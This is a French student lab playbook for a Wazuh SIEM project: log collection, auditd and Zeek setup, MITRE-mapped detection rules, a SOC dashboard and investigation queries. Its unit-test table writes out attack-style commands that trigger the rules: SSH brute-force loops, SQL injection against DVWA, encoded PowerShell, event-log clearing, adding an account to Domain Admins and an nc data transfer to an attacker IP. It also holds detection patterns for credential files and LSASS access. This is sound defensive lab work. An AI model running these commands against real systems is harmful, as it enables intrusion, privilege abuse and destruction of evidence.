+> **Fichier :** `captures/PA2/PA2-2-01_pc-user_AAAAMMJJ_soufiane.png`
+> **Rapport :** §3 (configuration des sources).
+
+> [!tip] 💾 COMMIT
+> **Branche :** `soufiane/pa2-gpo` · **Fichiers :** `siem/windows/gpo-secucorp-audit.html` (export : clic droit sur la GPO → *Enregistrer le rapport*), `siem/windows/auditpol-pc-user.txt`
+> **Message :** `feat(collecte): GPO d'audit avancé et journalisation PowerShell`
+
+---
+
+## PA2-3 — Configuration centralisée des agents Windows
+
+**Responsable :** Louki · **Où :** `siem`
+
+Les canaux `Security`, `System` et `Application` sont déjà collectés par la configuration par défaut de l'agent Windows. On ajoute les autres par groupe :
+
+```xml
+<!-- [siem] /var/ossec/etc/shared/windows/agent.conf -->
+<agent_config>
+  <localfile>
+    <location>Microsoft-Windows-Sysmon/Operational</location>
+    <log_format>eventchannel</log_format>
+  </localfile>
+  <localfile>
+    <location>Microsoft-Windows-PowerShell/Operational</location>
+    <log_format>eventchannel</log_format>
+  </localfile>
+  <localfile>
+    <location>Windows PowerShell</location>
+    <log_format>eventchannel</log_format>
+  </localfile>
+</agent_config>
+```
+
+```xml
+<!-- [siem] /var/ossec/etc/shared/dc/agent.conf -->
+<agent_config>
+  <localfile>
+    <location>Directory Service</location>
+    <log_format>eventchannel</log_format>
+  </localfile>
+</agent_config>
+```
+
+```bash
+sudo /var/ossec/bin/verify-agent-conf && sudo systemctl restart wazuh-manager
+```
+
+> [!warning] Filtre par défaut du canal Security
+> L'`ossec.conf` de l'agent Windows exclut quelques ID bruyants du canal Security (4656, 4658, 4663…). Aucun des ID utiles au projet n'en fait partie, mais **vérifier** la balise `<query>` sur `pc-user` (`C:\Program Files (x86)\ossec-agent\ossec.conf`).
+
+---
+
+## PA2-4 — `srv-web` : auditd, Apache, intégrité des fichiers
+
+**Responsables :** Soufiane (auditd), Louki (`agent.conf`)
+
+### Règles auditd
+
+```bash
+# [srv-web] /etc/audit/rules.d/secucorp.rules
+-a always,exit -F arch=b64 -S execve -F euid=0 -k root_cmd
+-a always,exit -F arch=b64 -S execve -F auid>=1000 -F auid!=4294967295 -k user_cmd
+-a always,exit -F arch=b64 -S execve -F uid=33 -k www_exec
+-w /etc/passwd -p wa -k identity
+-w /etc/shadow -p wa -k identity
+-w /etc/group -p wa -k identity
+-w /etc/sudoers -p wa -k sudoers
+-w /etc/sudoers.d/ -p wa -k sudoers
+-w /etc/crontab -p wa -k cron
+-w /etc/cron.d/ -p wa -k cron
+-w /var/spool/cron/ -p wa -k cron
+-w /root/.ssh/ -p wa -k ssh_keys
+-w /etc/ssh/sshd_config -p wa -k sshd_config
+```
+
+```bash
+augenrules --load && auditctl -l
+```
+
+> [!note] La clé `www_exec`
+> `uid=33` est `www-data`, l'utilisateur d'Apache. Apache ne lance normalement **aucun** programme : un `execve` par `www-data` (`id`, `whoami`, `bash`…) est la signature typique d'un webshell ou d'une injection de commande. Cette clé alimente la règle 100111.
+
+### Collecte
+
+```xml
+<!-- [siem] /var/ossec/etc/shared/linux-web/agent.conf -->
+<agent_config>
+  <localfile>
+    <log_format>audit</log_format>
+    <location>/var/log/audit/audit.log</location>
+  </localfile>
+  <localfile>
+    <log_format>apache</log_format>
+    <location>/var/log/apache2/access.log</location>
+  </localfile>
+  <localfile>
+    <log_format>apache</log_format>
+    <location>/var/log/apache2/error.log</location>
+  </localfile>
+  <syscheck>
+    <directories realtime="yes" check_all="yes">/var/www/html</directories>
+  </syscheck>
+</agent_config>
+```
+
+`/var/log/auth.log` et `/var/log/syslog` sont collectés par la configuration par défaut de l'agent Linux : **vérifier** dans `/var/ossec/etc/ossec.conf` de `srv-web` et ne pas les ajouter deux fois (sinon chaque événement compte double, ce qui fausse les seuils de brute force).
+
+---
+
+## PA2-5 — `lab-gw` : Zeek et journaux du pare-feu
+
+**Responsable :** Louki · **Où :** `lab-gw`, fenêtre ouverte
+
+```bash
+# [lab-gw] en tant que root — ⚠ À VÉRIFIER : dépôt officiel Zeek (paquets OBS) pour Debian 12
+echo 'deb http://download.opensuse.org/repositories/security:/zeek/Debian_12/ /' > /etc/apt/sources.list.d/zeek.list
+curl -fsSL https://download.opensuse.org/repositories/security:zeek/Debian_12/Release.key | gpg --dearmor > /etc/apt/trusted.gpg.d/security_zeek.gpg
+apt update && apt install -y zeek-lts rsyslog
+sed -i 's/^interface=.*/interface=wg0/' /opt/zeek/etc/node.cfg
+echo '@load policy/tuning/json-logs.zeek' >> /opt/zeek/share/zeek/site/local.zeek
+/opt/zeek/bin/zeekctl deploy
+ls /opt/zeek/logs/current/     # attendu : conn.log, dns.log, http.log…
+```
+
+> [!warning] Interface WireGuard
+> `wg0` est une interface IP sans en-tête Ethernet. Si Zeek ne voit rien, vérifier avec `tcpdump -ni wg0` que le trafic passe, puis consulter la documentation Zeek sur les captures de type « raw IP ».
+
+`rsyslog` écrit les journaux du noyau (lignes `LABGW-…` de nftables) dans `/var/log/kern.log`.
+
+```xml
+<!-- [siem] /var/ossec/etc/shared/network/agent.conf -->
+<agent_config>
+  <localfile>
+    <log_format>json</log_format>
+    <location>/opt/zeek/logs/current/conn.log</location>
+  </localfile>
+  <localfile>
+    <log_format>json</log_format>
+    <location>/opt/zeek/logs/current/http.log</location>
+  </localfile>
+  <localfile>
+    <log_format>json</log_format>
+    <location>/opt/zeek/logs/current/dns.log</location>
+  </localfile>
+  <localfile>
+    <log_format>syslog</log_format>
+    <location>/var/log/kern.log</location>
+  </localfile>
+</agent_config>
+```
+
+---
+
+## PA2-6 — Capture réseau continue (preuve réseau)
+
+**Responsable :** Louki · À démarrer **avant** le jalon J4 et à laisser tourner jusqu'à l'acquisition.
+
+```bash
+# [lab-gw] en tant que root
+mkdir -p /var/pcap && chmod 700 /var/pcap
+cat > /etc/systemd/system/pcap-labo.service <<'EOF'
+[Unit]
+Description=Capture continue du labo (rotation 500 Mo x 20)
+After=wg-quick@wg0.service
+[Service]
+ExecStart=/usr/bin/tcpdump -ni wg0 -s 0 -C 500 -W 20 -w /var/pcap/labo.pcap
+Restart=always
+[Install]
+WantedBy=multi-user.target
+EOF
+systemctl daemon-reload && systemctl enable --now pcap-labo
+```
+
+Ces fichiers deviendront une preuve (`EV-0xx_lab-gw_pcap`) en [[PC1-Acquisition-preuves]].
+
+---
+
+## PA2-7 — Validation : un événement test par source
+
+**Responsable :** Louki (requêtes) + Soufiane (actions sur ses VM) · Fermer la fenêtre d'installation **après** cette étape.
+
+| Source | Action test | Requête de vérification dans *Discover* (`wazuh-archives-*`) |
+|---|---|---|
+| Security (échec) | 1 mauvais mot de passe sur `pc-user` | `agent.name:pc-user and data.win.system.eventID:4625` |
+| Sysmon 1 | lancer `notepad.exe` | `data.win.system.channel:"Microsoft-Windows-Sysmon/Operational" and data.win.system.eventID:1` |
+| PowerShell 4104 | `Get-Date` dans PowerShell | `data.win.system.eventID:4104` |
+| AD (groupe) | ajouter puis retirer un compte test d'un groupe | `agent.name:srv-ad and data.win.system.eventID:(4728 or 4729)` |
+| auth.log | `ssh` raté vers `srv-web` | `agent.name:srv-web and location:"/var/log/auth.log"` |
+| auditd | `sudo id` sur `srv-web` | `data.audit.key:root_cmd` |
+| Apache | ouvrir `http://10.20.0.20/dvwa/` | `agent.name:srv-web and location:*access.log` |
+| FIM | `touch /var/www/html/test.txt` puis le supprimer | `rule.groups:syscheck and agent.name:srv-web` |
+| Zeek | `curl http://10.20.0.20/` depuis `attacker` | `agent.name:lab-gw and data.id.orig_h:"10.20.99.66"` |
+| nftables | `curl -m 3 https://example.com` | `agent.name:lab-gw and full_log:*LABGW-FWD-DROP*` |
+
+⚠ À VÉRIFIER : noms exacts des champs (préfixe `data.`) en dépliant un événement dans *Discover*. Corriger ce tableau si besoin : il resservira en partie B.
+
+> [!example] 📸 CAPTURE `PA2-7-01` à `PA2-7-10` — Une capture par source
+> **Quoi :** la requête, la plage de temps et au moins un événement déplié.
+> **Fichier :** `captures/PA2/PA2-7-0n_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 et annexe L2 (preuve que chaque source exigée remonte).
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pa2-collecte` · **Fichiers :** `siem/wazuh/shared/*/agent.conf`, `siem/linux/secucorp.rules`, `siem/network/zeek-local.zeek`, `siem/network/pcap-labo.service`, `siem/validation-sources.md` (le tableau rempli avec date et résultat)
+> **Message :** `feat(collecte): configuration centralisée et validation des 10 sources`
+
+**Jalon J2 atteint quand :** les 10 lignes du tableau sont validées et la fenêtre d'installation est **fermée**.
+
+
+==================== ./02-Playbook/PA3-Regles-detection.md ====================
+
+---
+titre: PA3 — Règles de détection et de corrélation (A3)
+tags: [siem, playbook, PA3, regles, mitre]
+---
+
+# PA3 — Règles de détection (partie A3, jalon J3)
+
+**Responsable :** Louki · **Relecteur :** Soufiane (qui exécute aussi les tests sur ses VM)
+**Prérequis :** [[PA2-Collecte-logs]] validé (toutes les sources remontent).
+
+Le sujet exige **au moins 8 règles** couvrant 8 thèmes, **chacune associée à une technique MITRE ATT&CK**. Le fichier livré contient **12 détections** (21 règles d'alerte + 3 briques), toutes balisées `<mitre>`.
+
+Fichier complet : `04-Livrables/modeles/secucorp_rules.xml` dans ce coffre → à copier dans `/var/ossec/etc/rules/secucorp_rules.xml` sur `siem`.
+
+---
+
+## PA3-1 — Correspondance exigences ↔ règles
+
+| Thème exigé par le sujet | Détection | Règles | MITRE ATT&CK | Niveau |
+|---|---|---|---|---|
+| Brute force SSH | D1 | 100101 (sur la brique 100122) | T1110.001 Password Guessing | 10 |
+| Brute force RDP / authentification AD | D2 | 100102 (sur la brique 100120 : 4625, 4771, 4776) | T1110.001, T1110.003 Password Spraying | 10 |
+| Connexion réussie après échecs | D3 | 100103 (SSH), 100130 (Windows) | T1110, T1078 Valid Accounts | 13 |
+| Création de compte | D4 | 100104 (4720), 100131 (`useradd`) | T1136.002 / T1136.001 Create Account | 8 |
+| Ajout à un groupe privilégié | D5 | 100105 (4728, 4732, 4756) | T1098 Account Manipulation | 12 |
+| Commandes suspectes : PowerShell encodé | D6 | 100106 (Sysmon 1), 100132 (4104) | T1059.001 PowerShell, T1027 Obfuscated Files | 12 |
+| Commandes suspectes : `whoami`, `net user`… | D7 | 100107 (unitaire), 100108 (rafale ≥ 4 en 60 s) | T1033, T1087.002, T1069.002 / T1087 | 6 / 10 |
+| Création de service ou de tâche planifiée | D8 | 100109 (7045, 4697), 100133 (4698), 100136 (`schtasks /create`), 100134 (cron, clés SSH) | T1543.003, T1053.005, T1053.003, T1098.004 | 10-11 |
+| Requêtes web suspectes : injection SQL | D9 | 100110 | T1190 Exploit Public-Facing Application | 8 |
+| Upload de fichier, webshell | D10 | 100111 (FIM : `.php` dans `/var/www/html`), 100135 (`www-data` lance un programme) | T1505.003 Web Shell | 13 |
+| Effacement des journaux | D11 | 100112 (1102, 104), 100137 (`wevtutil cl`…) | T1070.001 Clear Windows Event Logs | 14 |
+| Volume de trafic sortant anormal | D12 | 100113 (Zeek : ≥ 10 Mo du LAN vers EXT en une connexion) | T1048 Exfiltration Over Alternative Protocol, T1041 | 12 |
+
+> [!note] Pourquoi deux règles pour certains thèmes
+> Une seule source peut manquer un cas. Exemple D10 : la FIM voit le **dépôt** du webshell, auditd voit son **utilisation** (Apache qui lance `id` ou `bash`). Exemple D9 : les injections envoyées en **POST** n'apparaissent pas dans `access.log` (le corps n'y est pas journalisé), c'est 100135 qui prend le relais quand l'injection aboutit à une commande.
+
+---
+
+## PA3-2 — Logique des règles
+
+```mermaid
+flowchart LR
+  F1["5760… échecs SSH<br/>(groupe authentication_failed)"] --> B1["100122 brique SSH"]
+  B1 -- "8 en 120 s, même IP" --> R1["100101 brute force SSH"]
+  R1 -- "puis succès, même IP, 600 s" --> R3["100103 succès après échecs"]
+  W1["4625 / 4771 / 4776"] --> B2["100120 brique Windows"]
+  B2 -- "8 en 120 s, même ipAddress" --> R2["100102 brute force AD"]
+  R2 -- "puis 4624, même ipAddress" --> R30["100130"]
+  S1["Sysmon 1 : whoami, net…"] --> R7["100107"] -- "4 en 60 s, même machine" --> R8["100108 rafale"]
+```
+
+Trois mécanismes Wazuh sont utilisés :
+
+| Mécanisme | Balise | Exemple |
+|---|---|---|
+| Enfant d'une règle existante | `<if_sid>` / `<if_group>` + `<field>` | 100105 : un événement Windows dont l'ID est 4728 et le groupe est privilégié |
+| Fréquence | `frequency`, `timeframe`, `<if_matched_sid>`, `<same_srcip />` / `<same_field>` / `<same_location />` | 100101 : 8 échecs SSH de la même IP en 120 s |
+| Séquence (corrélation) | `<if_group>` (événement courant) + `<if_matched_sid>` (événement passé) + `timeframe` | 100103 : un succès précédé, dans les 600 s, d'un brute force de la même IP |
+
+---
+
+## PA3-3 — Déploiement
+
+```bash
+# [siem] en tant que louki
+sudo cp secucorp_rules.xml /var/ossec/etc/rules/secucorp_rules.xml
+sudo chown wazuh:wazuh /var/ossec/etc/rules/secucorp_rules.xml && sudo chmod 660 /var/ossec/etc/rules/secucorp_rules.xml
+sudo /var/ossec/bin/wazuh-analysisd -t && sudo systemctl restart wazuh-manager
+```
+
+`wazuh-analysisd -t` vérifie la syntaxe **avant** le redémarrage. S'il signale une erreur (balise inconnue, ID de parent inexistant), corriger avant de redémarrer : un manager qui ne redémarre pas ne collecte plus rien.
+
+---
+
+## PA3-4 — Raccorder les règles marquées ⚠
+
+Trois règles s'accrochent à des groupes ou ID du jeu de règles Wazuh dont le nom peut varier selon la version : 100131 (`if_sid 5902`), 100134 (`audit_watch_write`), 100135 (`audit_command`). Méthode :
+
+1. Produire l'événement réel (test de PA3-5).
+2. Copier son `full_log` depuis *Discover* (`wazuh-archives-*`).
+3. Le coller dans **Server management → Ruleset test** de l'interface (⚠ À VÉRIFIER, menu selon la version) ou dans `sudo /var/ossec/bin/wazuh-logtest`.
+4. Lire en *Phase 3* l'**ID et les groupes** de la règle qui correspondent, et remplacer `if_group` / `if_sid` dans la règle.
+5. Relancer le test jusqu'à voir la règle SecuCorp en *Phase 3*.
+
+Même méthode pour toute règle qui ne se déclenche pas.
+
+---
+
+## PA3-5 — Tests unitaires
+
+**Exécution :** Soufiane (sur ses VM) · **Observation :** Louki (alertes dans Wazuh) · Ces tests sont **génériques** et ne révèlent rien du scénario de [[PS-Scenario-attaque]].
+
+| Règle | Test | Où | Alerte attendue |
+|---|---|---|---|
+| 100101 | `for i in $(seq 10); do sshpass -p faux ssh -o StrictHostKeyChecking=no test@10.20.0.20 true; done` | attacker | 100101, srcip 10.20.99.66 |
+| 100103 | même boucle, puis une connexion SSH réussie avec un compte de test créé pour l'occasion | attacker | 100103 |
+| 100102 | `1..10 \| % { net use \\srv-ad\IPC$ /user:SECUCORP\test Faux$_ 2>$null }` | pc-user | 100102 sur srv-ad, ipAddress 10.20.0.40 |
+| 100130 | même boucle puis `net use \\srv-ad\IPC$ /user:SECUCORP\test <bon mot de passe>` | pc-user | 100130 |
+| 100104 | `New-ADUser test-pa3 -Enabled $false` | srv-ad | 100104 |
+| 100131 | `sudo useradd test-pa3` | srv-web | 100131 |
+| 100105 | `Add-ADGroupMember "Domain Admins" test-pa3` puis le retirer | srv-ad | 100105 |
+| 100106 | `powershell -enc VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAHQAZQBzAHQAIgA=` (affiche « test ») | pc-user | 100106 |
+| 100132 | `IEX ("Write-Output test")` dans PowerShell | pc-user | 100132 |
+| 100107 / 100108 | `whoami; whoami /groups; net user; net group "Domain Admins" /domain; nltest /dclist:secucorp` | pc-user | 100107 ×5 puis 100108 |
+| 100109 | `sc.exe create TestPA3 binPath= "C:\Windows\System32\notepad.exe"` puis `sc.exe delete TestPA3` | pc-user | 100109 |
+| 100133 / 100136 | `schtasks /create /tn TestPA3 /tr notepad.exe /sc once /st 23:59` puis `/delete` | pc-user | 100136 et 100133 |
+| 100134 | `sudo crontab -e` (ajouter une ligne commentée) | srv-web | 100134 |
+| 100110 | `curl "http://10.20.0.20/dvwa/vulnerabilities/sqli/?id=1'+or+'1'='1&Submit=Submit"` | attacker | 100110 |
+| 100111 | `sudo cp /var/www/html/dvwa/index.php /var/www/html/test-pa3.php` puis le supprimer | srv-web | 100111 |
+| 100135 | `sudo -u www-data id` | srv-web | 100135 |
+| 100112 | journal **Application** d'une VM de test : `wevtutil cl Application` ne déclenche que 104 ; pour 1102, effacer **Security** sur `pc-user` **avant J3** uniquement, et le noter dans le [[Journal-de-bord]] | pc-user | 100112 et 100137 |
+| 100113 | sur attacker : `nc -lvnp 9001 > /dev/null` ; sur srv-web : `head -c 15M /dev/urandom \| nc 10.20.99.66 9001` | srv-web → attacker | 100113 (à la **fin** de la connexion) |
+
+Nettoyer après chaque test (comptes, service, tâche, fichiers) et noter l'heure UTC de début et de fin de la campagne de tests dans le [[Journal-de-bord]] : en partie B, ces alertes de test devront être **écartées comme faux positifs connus**.
+
+> [!example] 📸 CAPTURE `PA3-5-01` à `PA3-5-12` — Une capture par détection
+> **Quoi :** l'alerte dans **Threat Hunting / Events** dépliée : `rule.id`, `rule.description`, `rule.mitre.id`, l'agent et l'heure.
+> **Fichier :** `captures/PA3/PA3-5-<nn>_siem_AAAAMMJJ_louki.png`
+> **Rapport :** annexe L2/L3 (preuve que chaque règle fonctionne).
+
+> [!example] 📸 CAPTURE `PA3-5-13` — Vue MITRE ATT&CK
+> **Quoi :** module **MITRE ATT&CK** de Wazuh après les tests : les tactiques couvertes s'allument.
+> **Fichier :** `captures/PA3/PA3-5-13_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 Architecture du SIEM (couverture de détection).
+
+Résultats consignés dans `siem/tests-regles.md` :
+
+```markdown
+| Règle | Test exécuté (UTC) | Par | Alerte reçue (UTC) | Résultat | Capture |
+|---|---|---|---|---|---|
+| 100101 | 2026-12-10T09:12:00Z | soufiane | 2026-12-10T09:12:07Z | ✅ | PA3-5-01 |
+```
+
+---
+
+## PA3-6 — Export (livrable L3) et gel du SIEM
+
+```bash
+# [siem]
+sudo cp /var/ossec/etc/rules/secucorp_rules.xml ~/export/
+sudo tar czf ~/export/wazuh-shared-agent-conf.tgz -C /var/ossec/etc/shared windows dc linux-web network
+sha256sum ~/export/* > ~/export/SHA256SUMS
+```
+
+Prendre l'instantané VMware **`siem-J3-regles-validees`**.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pa3-regles` · **Fichiers :** `siem/wazuh/rules/secucorp_rules.xml`, `siem/tests-regles.md`, `livrables/L3/` (XML + SHA256SUMS)
+> **Message :** `feat(regles): 12 détections MITRE testées (100101-100137)`
+
+**Jalon J3 atteint quand :** les 12 détections ont produit leur alerte de test, le tableau de bord ([[PA4-Tableau-de-bord-SOC]]) est exporté, la fenêtre d'installation est fermée, et Soufiane a le **feu vert** pour l'attaque.
+
+
+==================== ./02-Playbook/PA4-Tableau-de-bord-SOC.md ====================
+
+---
+titre: PA4 — Tableau de bord SOC (A4)
+tags: [siem, playbook, PA4, dashboard]
+---
+
+# PA4 — Tableau de bord SOC (partie A4, jalon J3)
+
+**Responsable :** Louki · **Relecteur :** Soufiane
+**Prérequis :** [[PA3-Regles-detection]] déployé, quelques alertes de test présentes (elles alimentent les graphiques).
+
+Le sujet exige au moins **un** tableau de bord présentant : tentatives d'authentification, alertes par gravité, top IP sources, répartition par machine. On construit **« SOC SecuCorp »** avec 7 visualisations : les 4 exigées + 3 utiles à l'investigation.
+
+Outil : **Explore → Visualize** de l'interface Wazuh (moteur OpenSearch Dashboards), index pattern `wazuh-alerts-*` ⚠ À VÉRIFIER (emplacement du menu selon la version).
+
+---
+
+## PA4-1 — Visualisations
+
+| # | Nom (préfixe `SOC -`) | Exigé | Type | Configuration |
+|---|---|---|---|---|
+| V1 | Tentatives d'authentification | ✅ | Ligne (ou barres empilées) | Axe X : *Date histogram* `timestamp`, intervalle auto. Séries : *Filters* → `rule.groups:authentication_failed` (« Échecs ») et `rule.groups:authentication_success` (« Succès ») |
+| V2 | Alertes par gravité | ✅ | Barres verticales | *Range* sur `rule.level` : 3-6 « Faible », 7-11 « Moyenne », 12-14 « Élevée », 15-16 « Critique » |
+| V3a | Top IP sources (Linux, web, réseau) | ✅ | Tableau | *Terms* `data.srcip`, taille 10, + sous-colonne *Terms* `agent.name` |
+| V3b | Top IP sources (Windows / AD) | ✅ | Tableau | *Terms* `data.win.eventdata.ipAddress`, taille 10, filtre `NOT data.win.eventdata.ipAddress:("-" or "127.0.0.1" or "::1")` |
+| V4 | Événements par machine | ✅ | Secteurs (donut) | *Terms* `agent.name`, taille 10 |
+| V5 | Détections SecuCorp par technique | ➕ | Barres horizontales | Filtre `rule.groups:secucorp` ; *Terms* `rule.mitre.id` puis `rule.id` |
+| V6 | Alertes élevées récentes | ➕ | Recherche enregistrée (Discover) | `rule.level >= 10` ; colonnes `timestamp`, `agent.name`, `rule.id`, `rule.description`, `data.srcip`, `data.win.eventdata.ipAddress` |
+
+> [!tip] Une seule IP source ?
+> Les IP arrivent dans deux champs selon la source (`data.srcip` pour Linux, Apache et Zeek ; `data.win.eventdata.ipAddress` pour Windows). Deux tableaux côte à côte sont plus fiables qu'un champ calculé. Le dire dans le rapport : c'est une limite de normalisation des données, que connaît tout analyste SOC.
+
+> [!warning] V4 et l'index
+> Sur `wazuh-alerts-*`, V4 compte les **alertes** par machine. Pour compter **tous les événements**, dupliquer V4 sur `wazuh-archives-*` (« SOC - Événements bruts par machine »). Mettre les deux : l'écart entre volume brut et alertes montre le travail de filtrage du SIEM.
+
+---
+
+## PA4-2 — Assemblage
+
+**Dashboards → Create new dashboard** → ajouter V1 à V6 :
+
+```text
+┌──────────────────────────────┬──────────────────┐
+│ V1 Tentatives d'auth.        │ V2 Gravité        │
+├──────────────┬───────────────┼──────────────────┤
+│ V3a Top IP   │ V3b Top IP Win│ V4 Par machine    │
+├──────────────┴───────────────┴──────────────────┤
+│ V5 Détections SecuCorp par technique MITRE       │
+├──────────────────────────────────────────────────┤
+│ V6 Alertes élevées récentes                      │
+└──────────────────────────────────────────────────┘
+```
+
+Enregistrer sous **SOC SecuCorp**, cocher « Store time with dashboard » avec la plage *Last 24 hours*.
+
+> [!example] 📸 CAPTURE `PA4-2-01` — Tableau de bord après les tests
+> **Quoi :** le tableau de bord complet, plage de temps couvrant la campagne de tests PA3-5.
+> **Fichier :** `captures/PA4/PA4-2-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 Architecture du SIEM. Une **seconde** capture sur la plage de l'attaque ira en §5 Détection de l'incident.
+
+---
+
+## PA4-3 — Export (livrable L3)
+
+**Dashboards Management → Saved objects** → cocher le tableau de bord **SOC SecuCorp** → **Export** avec « Include related objects » → fichier `.ndjson` ⚠ À VÉRIFIER (libellés selon la version).
+
+```bash
+# [PC de Louki]
+sha256sum soc-secucorp.ndjson >> livrables/L3/SHA256SUMS
+```
+
+Test de restauration (preuve que l'export est utilisable) : supprimer une visualisation, réimporter le `.ndjson`, vérifier qu'elle revient.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pa4-dashboard` · **Fichiers :** `siem/dashboard/soc-secucorp.ndjson`, `livrables/L3/soc-secucorp.ndjson`, `livrables/L3/SHA256SUMS`
+> **Message :** `feat(dashboard): tableau de bord SOC SecuCorp et export`
+
+Une fois PA3 et PA4 validés : instantané `siem-J3-regles-validees`, tag Git **`j3-siem-pret`**, et message à Soufiane : **feu vert pour l'attaque**.
+
+
+==================== ./02-Playbook/PB-Triage-investigation.md ====================
+
+---
+titre: PB — Triage, investigation depuis le SIEM, réponse initiale (B1-B3)
+tags: [siem, playbook, PB, investigation, triage]
+---
+
+# PB — Détection et investigation de l'incident (partie B, jalon J5)
+
+**Responsable :** Louki (à l'aveugle) · **Relecteur :** Soufiane, **seulement après** le tag `investigation-gelee`
+**Prérequis :** Soufiane a dit « terminé » (tag `attaque-terminee`).
+
+Tout est noté dans `investigation/` du dépôt, chaque ligne commençant par l'heure UTC (voir [[Conventions-captures-commits#4. Horodatage dans les notes]]).
+
+---
+
+## PB-0 — Ouvrir l'incident
+
+Créer `investigation/incident.md` :
+
+```markdown
+# INC-2026-001 — SecuCorp
+- Ouverture : 2026-12-15T16:40:00Z (louki)
+- Déclencheur : alertes Wazuh de niveau ≥ 12 + signalements de la direction (lenteurs, comptes verrouillés, fichiers modifiés)
+- Première alerte liée (à confirmer) :
+- Statut : TRIAGE
+```
+
+L'écart entre la **première alerte liée** et l'**heure d'ouverture** est le délai de détection (MTTD) : à indiquer au §5 du rapport.
+
+---
+
+## PB-1 — Triage des alertes (B1)
+
+### PB-1a — Extraire toutes les alertes de la période
+
+Dans *Threat Hunting* (ou *Discover* sur `wazuh-alerts-*`) : plage = depuis le tag `j3-siem-pret` jusqu'à maintenant, filtre `rule.level >= 5`. Exporter en CSV (**Reporting → Generate CSV** ou bouton *Export*) ⚠ À VÉRIFIER, puis :
+
+```bash
+sha256sum alertes_brutes_20261215.csv >> investigation/SHA256SUMS
+```
+
+### PB-1b — Classer chaque alerte
+
+| Classement | Critère | Exemple |
+|---|---|---|
+| **VP** — vrai positif | activité malveillante confirmée par une 2ᵉ source (autre journal, Zeek, machine) | 100111 + requête Apache vers le même fichier `.php` |
+| **FP** — faux positif | activité légitime, explicable, avec une justification écrite | création de compte par `adm.soufiane` sur `srv-ad` en journée, sans autre signal autour |
+| **TEST** | alerte produite pendant la campagne PA3-5 (plage notée dans le [[Journal-de-bord]]) | toutes les alertes `test-pa3` |
+| **À INVESTIGUER** | ni confirmé ni écarté | 100107 isolé sur `pc-user` |
+
+Un FP doit être **justifié**, pas supposé. Les actions `BRUIT` de Soufiane sont précisément là pour tester ce point (voir [[PS-Scenario-attaque#2. Règles du jeu (connues des deux)]]).
+
+### PB-1c — Prioriser
+
+Score = **Criticité de la règle** (1 à 4) × **Actif** (1 à 3) × **Périmètre** (1 à 3).
+
+| Facteur | 1 | 2 | 3 | 4 |
+|---|---|---|---|---|
+| Criticité (niveau Wazuh) | 5-7 | 8-10 | 11-13 | 14+ |
+| Actif touché | poste | serveur applicatif (`srv-web`) | contrôleur de domaine (`srv-ad`) | |
+| Périmètre | 1 machine | 2 machines | 3 machines ou plus / compte à privilèges | |
+
+Tableau `investigation/triage.md` :
+
+```markdown
+| # | Heure (UTC) | Règle | Machine | Résumé | Classement | Justification / 2ᵉ source | Score | Priorité |
+|---|---|---|---|---|---|---|---|---|
+| T-01 | 2026-12-15T14:31:02Z | 100111 | srv-web | /var/www/html/.../x.php ajouté | VP | Apache : POST upload 14:30:58Z même IP | 4×2×1=8 | P1 |
+```
+
+> [!example] 📸 CAPTURE `PB-1-01` — Tableau de bord sur la plage de l'attaque
+> **Quoi :** « SOC SecuCorp » avec la plage de l'incident, heure visible.
+> **Fichier :** `captures/PB/PB-1-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §5 Détection de l'incident.
+
+---
+
+## PB-2 — Investigation depuis le SIEM (B2)
+
+### PB-2a — Règle de documentation
+
+Chaque recherche reçoit un identifiant `Q-nn` et une entrée dans `investigation/requetes.md` :
+
+```markdown
+## Q-07 — Tout ce qu'a fait l'IP 10.20.99.66
+- Index : wazuh-archives-*      - Plage : 2026-12-15T13:00:00Z → 2026-12-15T18:00:00Z
+- Requête (DQL) : data.srcip:"10.20.99.66" or data.id.orig_h:"10.20.99.66" or data.id.resp_h:"10.20.99.66"
+- Résultat : 1 284 événements ; premier 13:58:41Z (Zeek, balayage), dernier 17:02:10Z
+- Conclusion : …    - Capture : PB-2-07    - Pivot suivant : Q-08
+```
+
+> [!example] 📸 CAPTURE `PB-2-nn` — Une par requête
+> **Quoi :** barre de requête + sélecteur de plage + résultats.
+> **Fichier :** `captures/PB/PB-2-nn_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §6 Analyse détaillée (et annexes).
+
+### PB-2b — Bibliothèque de requêtes de pivot
+
+⚠ À VÉRIFIER : noms de champs selon votre index (déplier un événement). Utiliser `wazuh-archives-*` pour voir aussi ce qui n'a pas déclenché d'alerte.
+
+| Pivot | Requête DQL |
+|---|---|
+| **IP** (toutes sources) | `data.srcip:"<ip>" or data.win.eventdata.ipAddress:*<ip>* or data.id.orig_h:"<ip>" or data.id.resp_h:"<ip>"` |
+| **Utilisateur** | `data.win.eventdata.targetUserName:"<compte>" or data.win.eventdata.subjectUserName:"<compte>" or data.dstuser:"<compte>" or data.win.eventdata.user:*<compte>*` |
+| **Machine** | `agent.name:"<machine>"` (puis trier par `timestamp`) |
+| **Processus** (Sysmon) | `data.win.eventdata.processGuid:"{<guid>}" or data.win.eventdata.parentProcessGuid:"{<guid>}"` → remonter et descendre l'arbre |
+| Ouvertures de session réseau / RDP | `data.win.system.eventID:4624 and data.win.eventdata.logonType:(3 or 10)` |
+| Ouvertures avec privilèges | `data.win.system.eventID:4672 and not data.win.eventdata.subjectUserName:*$` |
+| Connexions sortantes d'un processus | `data.win.system.eventID:3 and data.win.eventdata.image:*<nom>*` |
+| Fichiers créés | `data.win.system.eventID:11 and agent.name:"<machine>"` |
+| Clés de registre de démarrage | `data.win.system.eventID:13 and data.win.eventdata.targetObject:*CurrentVersion\\Run*` |
+| Accès à LSASS | `data.win.system.eventID:10 and data.win.eventdata.targetImage:*lsass.exe` |
+| Web : requêtes d'une IP | `agent.name:srv-web and location:*access.log and data.srcip:"<ip>"` |
+| Web : uploads et fichiers PHP | `data.url:*uploads* or data.url:*.php?*` |
+| Commandes du serveur web | `data.audit.key:www_exec` |
+| Commandes root / utilisateurs | `data.audit.key:(root_cmd or user_cmd)` |
+| SSH | `agent.name:srv-web and location:"/var/log/auth.log" and full_log:*sshd*` |
